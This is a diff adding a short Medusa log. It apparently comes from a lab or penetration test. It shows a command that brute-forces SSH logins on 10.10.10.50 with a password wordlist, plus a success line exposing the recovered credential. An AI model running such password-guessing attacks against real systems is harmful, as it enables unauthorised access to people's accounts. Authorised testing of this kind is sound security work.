@@ -1,0 +1,4 @@
+# Medusa v.2.3 (2026-12-04 18:33:37)
+# medusa -h 10.10.10.50 -u alvoteste -P wordlists/senhas.txt -M ssh -O resultados/medusa-ssh.txt
+2026-12-04 18:34:02 ACCOUNT FOUND: [ssh] Host: 10.10.10.50 User: alvoteste Password: teste123 [SUCCESS]
+# Medusa has finished (2026-12-04 18:34:02).
